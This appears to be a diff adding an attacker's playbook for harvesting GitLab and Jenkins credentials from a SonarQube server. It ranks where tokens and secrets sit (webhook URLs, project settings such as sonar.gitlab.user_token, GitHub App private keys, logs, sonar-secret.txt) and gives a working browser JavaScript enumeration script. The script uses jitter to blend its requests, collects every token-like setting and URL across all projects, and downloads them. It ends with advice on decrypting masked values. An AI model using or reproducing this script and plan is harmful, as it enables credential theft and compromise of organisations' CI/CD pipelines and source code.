@@ -1,0 +1,285 @@
+
+ High-value order for GitLab/Jenkins credentials
+
+ 1. Webhooks — global and per project
+   - GET /api/webhooks/list
+   - GET /api/webhooks/list?project=<key>
+   - Jenkins URLs often contain ?token=....
+   - GitLab pipeline-trigger URLs often contain /trigger/pipeline?token=....
+   - GitLab webhook URLs may contain private_token=....
+   - The webhook secret field is SonarQube’s HMAC secret, not a Jenkins/GitLab credential. The url is the target.
+ 2. Project-level settings
+   - GET /api/settings/values?component=<projectKey>
+   - Highest-value keys:
+```text
+sonar.gitlab.user_token
+sonar.gitlab.project_id
+sonar.gitlab.url
+sonar.azure.personalAccessToken
+sonar.azure.*
+sonar.github.*
+sonar.bitbucket.*
+```
+   - sonar.gitlab.user_token is often a GitLab personal access token used for merge-request decoration. That is
+     directly usable against GitLab.
+ 3. Global ALM/DevOps settings
+   - GET /api/alm_settings/list
+   - GET /api/settings/values
+   - Look for:
+```text
+sonar.auth.gitlab.clientId
+sonar.auth.gitlab.clientSecret
+sonar.auth.gitlab.url
+sonar.auth.github.clientId
+sonar.auth.github.clientSecret
+sonar.auth.github.appPrivateKey
+sonar.auth.github.appId
+sonar.auth.bitbucket.clientId
+sonar.auth.bitbucket.clientSecret
+sonar.auth.microsoft.clientId
+sonar.auth.microsoft.clientSecret
+```
+   - The GitHub App private key and GitLab project token are the highest impact. OAuth client secrets are useful but
+     often require an authorization flow.
+ 4. Project links
+   - GET /api/project_links/search?project=<key>
+   - Jenkins job URLs, GitLab repo URLs, CI dashboards, sometimes query tokens.
+ 5. Logs
+   - Webhook/ALM failure logs may contain full URLs with tokens.
+   - /api/system/logs if available.
+ 6. SonarQube user tokens
+   - Existing tokens are hashed; cannot be retrieved.
+   - Admin can generate a new token for a user, but that only gives SonarQube API access, not Jenkins/GitLab.
+   - Deprioritize for this goal.
+ 7. Filesystem/DB
+   - conf/sonar.properties for DB password.
+   - conf/sonar-secret.txt plus DB access to decrypt masked settings.
+   - Environment/JDBC secrets.
+
+ Important: SonarQube generally does not store Jenkins credentials. Jenkins tokens are most likely in webhook URLs and
+ project links. GitLab credentials are most likely in project-level sonar.gitlab.user_token and GitLab ALM settings.
+
+ JS enumeration script with 200 ms jitter
+
+ Run on the SonarQube origin. It enumerates global webhooks, global settings, ALM settings, every project’s
+ webhooks/settings/links, and saves findings in window.__sonarFindings.
+
+```javascript
+(async () => {
+  const BASE = (prompt("SonarQube base URL:", location.origin) || location.origin)
+    .replace(/\/+$/, "");
+
+  const TOKEN = prompt("SonarQube admin token (blank for Basic):") || "";
+  const USER = TOKEN ? "" : (prompt("SonarQube admin username:") || "");
+  const PASS = TOKEN ? "" : (prompt("SonarQube admin password:") || "");
+  const MAX_PROJECTS = Number(prompt("Max projects to scan:", "500")) || 500;
+
+  const auth = TOKEN
+    ? { Authorization: `Bearer ${TOKEN}` }
+    : { Authorization: "Basic " + btoa(`${USER}:${PASS}`) };
+
+  const headers = { ...auth, Accept: "application/json" };
+
+  const sleep = ms => new Promise(r => setTimeout(r, ms));
+  const jitter = () => sleep(200 + Math.random() * 200); // 200–400 ms
+
+  const findings = {
+    webhooks: [],
+    settings: [],
+    projectLinks: [],
+    almSettings: [],
+    errors: []
+  };
+
+  let requests = 0;
+
+  async function api(path) {
+    await jitter();
+    requests++;
+
+    let res;
+    try {
+      res = await fetch(BASE + path, {
+        credentials: "omit",
+        headers
+      });
+    } catch (e) {
+      findings.errors.push({ path, error: e.message });
+      return null;
+    }
+
+    const text = await res.text();
+    let body = null;
+    try { body = text ? JSON.parse(text) : null; } catch {}
+
+    if (!res.ok) {
+      findings.errors.push({
+        path,
+        status: res.status,
+        body: text.slice(0, 300)
+      });
+
+      if (res.status === 401) throw new Error("Unauthorized");
+      return null;
+    }
+
+    return body;
+  }
+
+  function interestingSetting(key) {
+    return
+/(sonar\.(gitlab|github|azure|bitbucket|microsoft)|jenkins|webhook|token|secret|password|ldap|saml|scm)/i.test(key);
+  }
+
+  function interestingUrl(url) {
+    return /(jenkins|gitlab|github|azure|bitbucket|token=|private_token|access_token|trigger\/pipeline|job\/)/i.test(url
+|| "");
+  }
+
+  // 1. Global webhooks
+  const wh = await api("/api/webhooks/list");
+  for (const w of (wh?.webhooks || [])) {
+    findings.webhooks.push({
+      scope: "global",
+      key: w.key,
+      name: w.name,
+      url: w.url,
+      tokenLike: interestingUrl(w.url)
+    });
+  }
+
+  // 2. Global ALM settings
+  const alm = await api("/api/alm_settings/list");
+  const almList = Array.isArray(alm)
+    ? alm
+    : (alm?.almSettings || alm?.settings || []);
+
+  for (const a of almList) {
+    findings.almSettings.push({ scope: "global", ...a });
+  }
+
+  // 3. Global settings
+  const gs = await api("/api/settings/values");
+  for (const s of (gs?.settings || [])) {
+    if (!interestingSetting(s.key)) continue;
+    findings.settings.push({
+      scope: "global",
+      key: s.key,
+      value: s.value ?? s.values ?? null
+    });
+  }
+
+  // 4. Project list
+  const projects = [];
+  let page = 1;
+
+  while (projects.length < MAX_PROJECTS) {
+    const data = await api(
+      `/api/projects/search?ps=500&p=${page}&qualifiers=TRK`
+    );
+    if (!data) break;
+
+    const batch = data.components || [];
+    projects.push(...batch);
+
+    const total = data.paging?.total ?? projects.length;
+    if (projects.length >= total || batch.length === 0) break;
+    page++;
+  }
+
+  const projectList = projects.slice(0, MAX_PROJECTS);
+  console.log(`Projects discovered: ${projectList.length}`);
+
+  // 5. Per-project webhooks, settings, links
+  for (let i = 0; i < projectList.length; i++) {
+    const p = projectList[i];
+    const key = p.key;
+
+    const pwh = await api(
+      `/api/webhooks/list?project=${encodeURIComponent(key)}`
+    );
+    for (const w of (pwh?.webhooks || [])) {
+      findings.webhooks.push({
+        scope: "project",
+        project: key,
+        key: w.key,
+        name: w.name,
+        url: w.url,
+        tokenLike: interestingUrl(w.url)
+      });
+    }
+
+    const ps = await api(
+      `/api/settings/values?component=${encodeURIComponent(key)}`
+    );
+    for (const s of (ps?.settings || [])) {
+      if (!interestingSetting(s.key)) continue;
+      findings.settings.push({
+        scope: "project",
+        project: key,
+        key: s.key,
+        value: s.value ?? s.values ?? null
+      });
+    }
+
+    const links = await api(
+      `/api/project_links/search?project=${encodeURIComponent(key)}`
+    );
+    for (const l of (links?.links || [])) {
+      if (!interestingUrl(l.url)) continue;
+      findings.projectLinks.push({
+        project: key,
+        name: l.name,
+        type: l.type,
+        url: l.url
+      });
+    }
+
+    if ((i + 1) % 10 === 0 || i === projectList.length - 1) {
+      console.log(
+        `projects ${i + 1}/${projectList.length} | requests ${requests} | ` +
+        `webhooks ${findings.webhooks.length} | ` +
+        `settings ${findings.settings.length} | ` +
+        `links ${findings.projectLinks.length}`
+      );
+    }
+  }
+
+  window.__sonarFindings = findings;
+
+  console.log("Saved in window.__sonarFindings");
+  console.table(findings.webhooks);
+  console.table(findings.settings);
+  console.table(findings.projectLinks);
+  console.table(findings.almSettings);
+
+  // Download JSON
+  const blob = new Blob(
+    [JSON.stringify(findings, null, 2)],
+    { type: "application/json" }
+  );
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement("a");
+  a.href = url;
+  a.download = `sonarqube-findings-${Date.now()}.json`;
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
+  setTimeout(() => URL.revokeObjectURL(url), 60_000);
+
+  return findings;
+})().catch(e => console.error("Stopped:", e.message));
+```
+
+ What the script reports
+
+ - All webhook URLs, global and per project.
+ - Any webhook URL containing token=, private_token, access_token, /trigger/pipeline, or /job/.
+ - Global and project settings matching GitLab, GitHub, Azure, Bitbucket, Jenkins, token, secret, password, LDAP, SAML,
+   SCM.
+ - Project links to Jenkins/GitLab/GitHub/Azure/Bitbucket.
+ - ALM settings.
+ - HTTP errors.
+
+ Values marked ******** are masked by SonarQube. To decrypt them, you need conf/sonar-secret.txt and access to the
+ properties table in the database.
